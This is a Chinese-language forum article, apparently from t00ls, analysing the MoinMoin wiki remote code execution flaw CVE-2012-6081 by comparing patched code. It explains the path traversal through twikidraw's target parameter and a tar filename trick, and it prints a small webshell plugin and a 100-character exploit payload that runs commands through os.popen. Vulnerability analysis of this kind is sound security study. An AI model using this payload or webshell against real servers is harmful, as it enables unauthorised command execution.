@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Moinmoin远程代码执行漏洞分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Moinmoin远程代码执行漏洞分析</h1>
+
+<div class="meta">
+
+作者：唐门三少
+
+<br>
+
+发布时间：2013-11-26 16:24:06
+
+<br>
+
+浏览：12507
+
+&nbsp;&nbsp;
+
+评论：24
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Moinmoin远程代码执行漏洞分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-11-26 16:24:06</span>
+<span class="meta_comments"><a href="articles-25006.html#comments">24</a></span>
+                        <span class="meta_author"><a href="members-profile-5945.html" title="唐门三少" rel="author" class="article-meta-data"><i class="fa fa-user"></i>唐门三少</a></span>
+                        <span class="meta_eyes">12507</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<strong><font size="4"><font color="Red">有基友表示需要原文的链接，放到开头这里了<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.pentesterlab.com%2Fexercises%2Fcve-2012-6081%2F" target="_blank">https://www.pentesterlab.com/exercises/cve-2012-6081/</a></font></font></strong><br>
+<font size="4"><strong>0x01 摘要</strong></font><br>
+&nbsp; &nbsp;&nbsp; &nbsp; 在PentesterLab上看到的一个python写的wiki系统漏洞分析，感觉比较经典，正好拿来学习下python脚本漏洞的挖掘。<br>
+<br>
+<font size="4"><strong>0x02 补丁分析与利用过程</strong></font><br>
+&nbsp; &nbsp;&nbsp; &nbsp; 这个漏洞官方已经进行了修补，我们通过对比前后版本代码来确定漏洞位置，对比后发现在AttachFile.py，twikidraw.py和anywikidraw.py两个文件发生了变化，如下图所示：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/1311261615f34d065e441177a9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/1311261615f34d065e441177a9.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/131126161593df4b37295584dd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/131126161593df4b37295584dd.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/1311261615b6fe32a2ade75261.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/1311261615b6fe32a2ade75261.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;可以看出在twikidraw.py和anywikidraw.py两个文件都添加了一行使用tainfilename方法处理target参数的代码，而在AttachFile.py文件添加的注释中刚好解释了这一原因，是为了防止恶意用户通过使用目录遍历符（../）来进行目录遍历和代码执行攻击。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;根据应用程序执行流程，定位到twikidraw.py文件中同名类的execute方法，发现其中执行的save方法可以将用户提交的内容本地保存到target参数所指向的文件。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;MoinMoin这套应用程序为用户提供了一个插件目录，用户可以根据自己的需求来写py类型的插件。这样一来我们的利用目的也就明确了，通过target参数过滤不严的问题，向插件目录写一个插件（py脚本）来实现代码执行。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;通过查询MoinMoin文档，决定写一个action插件，这种插件API就像下面这样：<div id="code0"><pre><code class="py">def execute(pagename, request):<br>
+[...]</code></pre></div>根据API，我们实现了一个执行系统命令的插件：<div id="code1"><pre><code class="py">import os<br>
+def execute(pagename, request):<br>
+stream = os.popen(request.values['cmd'])<br>
+request.write(stream.read())</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/1311261618fc5027eda3622efe.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/1311261618fc5027eda3622efe.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp; 不过到这里还并没有结束，在save方法会通过AttachFile.py文件中的put方法，将上传文件内容放入一个tar文件中。代码如下所示：<div id="code2"><pre><code class="py">ci.put('drawing' + ext, filecontent, content_length)</code></pre></div>其中ext为上传文件的后缀名。所以也就是说，我们不能通过content来上传py脚本了。不过查看tar的描述，我们可以看到这样一段话：<br>
+<div class="quote"><blockquote>Traditionally, old tars have a limit of 100 characters. GNU tar attempted two different approaches to overcome this limit, using and extending a format specified by a draft of some P1003.1. The first way was not that successful, and involved `@MaNgLeD@' file names, or such; while a second approach used `././@LongLink' and other tricks, yielding better success. In theory, GNU tar should be able to handle file names of practically unlimited length. So, if GNU tar fails to dump and retrieve files having more than 100 characters, then there is a bug in GNU tar, indeed.</blockquote></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;大意是说tar会将文件名一起放入到tar文件中，并且不做任何压缩处理。但是如果文件大小超过100个字符，那么将会在文件头处添加“././@LongLink”作为标识。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;由此我们重新整理思路，我们可以通过上传文件的后缀名来将py脚本保存至target指向的文件。但是我们面临三点限制：<br>
+1. 应用程序使用os.path.splitext方法切割后缀名，所以后缀名必须是一个以“.”开始的字符串，并且后面的内容中不能再有“.”了，否则就会被作为后缀名再次进行切割。也就是说我们上传文件的文件名要像这样“drawing.PAYLOAD”<br>
+2. 由于文件名会被一起放入在文件中，所以我们要确保文件名不会导致python语法出错<br>
+3. 最后就是之前我们提到的，确保文件名处最多只有100个字符<br>
+&nbsp; &nbsp;&nbsp; &nbsp;第一个问题可以通过将PAYLOAD中的“.”用八进制进制编码“\56”代替。对于第二个问题，我们可以在同一行中使用if()else()，来确保不会出现语法错误，即drawing.z if()else()。然后后我们尽可能的压缩我们的PAYLOAD成下面这个样子，刚好100个字符。<div id="code3"><pre><code class="py">payload = "drawing.s if()else()\nimport os\ndef<br>
+execute(p,r):exec\"print&gt;&gt;r,os\\56popen(r\\56values['c'])\\56read()\""</code></pre></div><font size="4"><strong>0x03 漏洞重现</strong></font><br>
+&nbsp; &nbsp;&nbsp; &nbsp;通过Burp suite抓取访问twikidraw代码的数据包，并定位上传内容的POST数据。如下图所示：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/131126162299652daa1c1fe1af.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/131126162299652daa1c1fe1af.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/1311261622e57560576d9e1f1f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/1311261622e57560576d9e1f1f.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;修改target参数和filename表单<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/131126162235be7cfab2704e1c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/131126162235be7cfab2704e1c.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;提交表单后，访问插件shell，提交参数c为uname –a，效果如下图所示：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/13112616229fb0aa8f36df6b86.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/13112616229fb0aa8f36df6b86.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/45_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5945.html"><span>唐门三少</span></a><span class="posts">17篇文章</span><span class="posts">105篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/iamtang3" target="_blank"></a><li><a href="http://weibo.com/iamtang3" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/iamtang3" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
